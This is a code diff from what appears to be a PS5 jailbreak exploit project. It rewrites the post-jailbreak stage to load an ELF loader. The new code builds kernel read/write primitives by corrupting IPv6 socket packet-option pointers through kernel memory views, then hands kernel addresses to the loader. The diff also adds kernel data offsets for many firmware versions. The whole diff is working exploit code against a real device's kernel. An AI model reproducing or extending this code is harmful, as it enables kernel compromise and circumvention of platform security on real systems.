@@ -78,76 +78,81 @@ function patch_proc(p, kp) {
 }
 
 async function post_jailbreak() {
-  const kexp_u8 = await load_file('src/ps5/kexp.bin');
-  const elfldr_u8 = await load_file('src/ps5/elfldr.elf');
+  await load_script('src/elf.js');
 
-  const kexp_addr = kexp_u8.buffer.data();
-  const kexp_page_size = kexp_u8.length.alignUp(PAGE_SIZE);
+  const elfldr_u8 = await load_file('src/ps5/elfldr-ps5.elf');
 
-  logger.debug(`kexp_addr: ${kexp_addr}`);
-  logger.debug(`kexp_page_size: ${kexp_page_size.hex()}`);
+  let elfldr;
 
-  const elfldr_addr = elfldr_u8.buffer.data();
-  const elfldr_size = elfldr_u8.length;
+  try {
+    elfldr = new Elf('elfldr', elfldr_u8);
+    elfldr.load();
 
-  logger.debug(`elfldr_addr: ${elfldr_addr}`);
-  logger.debug(`elfldr_size: ${elfldr_size.hex()}`);
+    // make elfldr args
+    const make_krw_socket = function () {
+      const sock = make_socket(AF_INET6, SOCK_DGRAM);
 
-  const exec_fd = fn.jitshm_create.invoke(0, kexp_page_size, 7);
-  logger.debug(`exec_fd: ${exec_fd}`);
+      fhold(fget(sock));
 
-  const map_addr = fn.mmap.invoke(0, kexp_page_size, 7, 0, exec_fd, 0);
-  logger.debug(`map_addr: ${map_addr}`);
+      const in6_pktinfo = mem.alloc(0x14);
 
-  if (map_addr.eq(-1)) {
-    throw new SyscallError(`Unable to map memory with size ${kexp_page_size.hex(false)}`);
+      if (fn.setsockopt.invoke(sock, IPPROTO_IPV6, IPV6_PKTINFO, in6_pktinfo, 0x14) == -1) {
+        throw new SyscallError(`Unable to set socket ${sock} option IPV6_PKTINFO !!`);
+      }
+
+      mem.free(in6_pktinfo);
+
+      return sock;
+    };
+
+    const rwpair = new Uint32Array(2);
+    const rwpipe = new Uint32Array(2);
+    const payload_out = mem.alloc(4);
+    const elfldr_args = mem.alloc(0x30);
+
+    [rwpair[0], rwpair[1]] = [make_krw_socket(), make_krw_socket()];
+
+    const master_in6p_outputopts = get_in6p_outputopts(rwpair[0]);
+    const victim_in6p_outputopts = get_in6p_outputopts(rwpair[1]);
+
+    kview(master_in6p_outputopts).setBInt(0x10, victim_in6p_outputopts.add(0x10), true); // pktopts.ip6po_pktinfo = &pktopts.ip6po_pktinfo
+
+    [rwpipe[0], rwpipe[1]] = make_pipe();
+
+    const rpipe_fp = fget(rwpipe[0]);
+    const rpipe_f_data = kview(rpipe_fp).getBInt(0, true);
+
+    const rwpipe_addr = rwpipe.buffer.data();
+    const rwpair_addr = rwpair.buffer.data();
+    const _close_addr = libkernel_base.add(impl.lk_close);
+    const kernel_data_base = kernel_base.add(impl.k_data);
+
+    arw.view(elfldr_args).setBInt(0x00, _close_addr, true);
+    arw.view(elfldr_args).setBInt(0x08, rwpipe_addr, true);
+    arw.view(elfldr_args).setBInt(0x10, rwpair_addr, true);
+    arw.view(elfldr_args).setBInt(0x18, rpipe_f_data, true);
+    arw.view(elfldr_args).setBInt(0x20, kernel_data_base, true);
+    arw.view(elfldr_args).setBInt(0x28, payload_out, true);
+
+    elfldr.run(elfldr_args);
+
+    const ret = arw.view(payload_out).getInt32(0, true);
+    if (ret === -1) {
+      throw new Error('Unable to load elfldr !!');
+    }
+
+    logger.info(`elfldr returned ${ret} !!`);
+
+    mem.free(payload_out);
+    mem.free(elfldr_args);
+  } catch (e) {
+    logger.error(e.message);
+    logger.error(e.stack);
+  } finally {
+    if (elfldr) {
+      elfldr.unload();
+    }
   }
-
-  mem.copy(map_addr, kexp_addr, kexp_u8.length);
-
-  const pthread_addr_addr = mem.alloc(8);
-  const payload_args = mem.alloc(0x28);
-
-  logger.debug(`payload_args: ${payload_args}`);
-
-  arw.view(payload_args).setInt32(0x00, master_pipe[0], true);
-  arw.view(payload_args).setInt32(0x04, master_pipe[1], true);
-  arw.view(payload_args).setInt32(0x08, victim_pipe[0], true);
-  arw.view(payload_args).setInt32(0x0c, victim_pipe[1], true);
-  arw.view(payload_args).setBInt(0x10, allproc, true);
-  arw.view(payload_args).setBInt(0x18, elfldr_addr, true);
-  arw.view(payload_args).setBInt(0x20, elfldr_size, true);
-
-  if (fn.pthread_create.invoke(pthread_addr_addr, 0, map_addr, payload_args)) {
-    throw new Error('Unable to create bin thread !!');
-  }
-
-  const pthread_addr = arw.view(pthread_addr_addr).getBInt(0, true);
-  const pthread_id = arw.view(pthread_addr).getBInt(0, true);
-
-  logger.info(`Created bin thread with id ${pthread_id} !!`);
-
-  const ret_addr = mem.alloc(8);
-
-  if (fn.pthread_join.invoke(pthread_addr, ret_addr)) {
-    throw new Error(`Unable to join thread ${pthread_id} !!`);
-  }
-
-  const ret = arw.view(ret_addr).getInt32(0, true);
-
-  logger.info(`bin returned ${ret} !!`);
-
-  if (fn.munmap.invoke(map_addr, kexp_page_size)) {
-    throw new SyscallError(`Unable to munmap ${map_addr} !!`);
-  }
-
-  if (fn.close.invoke(exec_fd) === -1) {
-    throw new SyscallError(`Unable to close fd ${exec_fd} !!`);
-  }
-
-  mem.free(pthread_addr_addr);
-  mem.free(payload_args);
-  mem.free(ret_addr);
 }
 
 const impl_map = {
@@ -159,6 +164,7 @@ const impl_map = {
       k_dynlib_status: 0x118,
       k_allproc: 0x333dc58,
       k_aio_table: 0xc00,
+      k_data: 0xbd0000,
 
       lk_close: 0x33980,
       lk__error: 0x1cf70,
@@ -358,6 +364,7 @@ const impl_map = {
       k_route_output_rtmsg2_ret: 0xa48c47,
       k_ntpadj_lock: 0x190f758,
       k_allproc: 0x33edcb8,
+      k_data: 0xc00000,
 
       lk_close: 0x34030,
       lk__error: 0x1d2a0,
@@ -507,6 +514,7 @@ const impl_map = {
       k_route_output_rtmsg2_ret: 0xa7884f,
       k_ntpadj_lock: 0x1a3efb8,
       k_allproc: 0x355dd00,
+      k_data: 0xc40000,
 
       lk_close: 0x35680,
       lk__error: 0x1d830,
@@ -656,6 +664,7 @@ const impl_map = {
       k_ntpadj_lock: 0x1a7f478,
       k_allproc: 0x34c9d20,
       k_aio_table: 0xc28,
+      k_data: 0xc60000,
 
       lk_close: 0x36660,
       lk__error: 0x1e050,
@@ -794,6 +803,7 @@ const impl_map = {
       k_ntpadj_lock: 0x1a6fe18,
       k_allproc: 0x34a9d50,
       k_aio_table: 0xc38,
+      k_data: 0xc50000,
 
       lk_close: 0x37210,
       lk__error: 0x1e7b0,
@@ -1013,6 +1023,7 @@ const impl_map = {
       k_ntpadj_lock: 0x1a8ff48,
       k_dynlib_status: 0x140,
       k_allproc: 0x34e5d50,
+      k_data: 0xc70000,
 
       lk_close: 0x1af90,
       lk__error: 0xeb50,
@@ -1160,6 +1171,7 @@ const impl_map = {
       k_route_output_rtmsg2_ret: 0xac1451,
       k_ntpadj_lock: 0x1a588e8,
       k_allproc: 0x33f5d50,
+      k_data: 0xca0000,
 
       lk_close: 0x1b7b0,
       lk__error: 0xf160,
@@ -1418,6 +1430,7 @@ const impl_map = {
       k_ntpadj_lock: 0x1a78978,
       k_allproc: 0x3425d70,
       k_aio_table: 0xc40,
+      k_data: 0xcc0000,
 
       lk_close: 0x1ba10,
       lk__error: 0xf0d0,
@@ -1500,6 +1513,7 @@ const impl_map = {
       k_route_output_rtmsg2_ret: 0xb52b61,
       k_ntpadj_lock: 0x1af9f18,
       k_allproc: 0x35a5d70,
+      k_data: 0xd30000,
 
       lk_close: 0x1bd30,
       lk__error: 0xf340,
@@ -1646,8 +1660,9 @@ const impl_map = {
       k_sysctl___kern_smp_cpus: 0x294b400,
       k_route_output_rtmsg2_ret: 0xb6ec71,
       k_ntpadj_lock: 0x1b1ab78,
-      k_aio_table: 0xc48,
       k_allproc: 0x35d5e00,
+      k_aio_table: 0xc48,
+      k_data: 0xd50000,
 
       lk_close: 0x1c280,
       lk__error: 0xf740,
@@ -1733,6 +1748,7 @@ const impl_map = {
       k_route_output_rtmsg2_ret: 0xad8582,
       k_ntpadj_lock: 0x1a8ba78,
       k_allproc: 0x3575e00,
+      k_data: 0xcb0000,
 
       lk_close: 0x1c310,
       lk__error: 0xf7d0,
@@ -1879,6 +1895,7 @@ const impl_map = {
       k_route_output_rtmsg2_ret: 0xae2da0,
       k_ntpadj_lock: 0x1a9bab8,
       k_allproc: 0x3589e80,
+      k_data: 0xcc0000,
     },
   },
 };
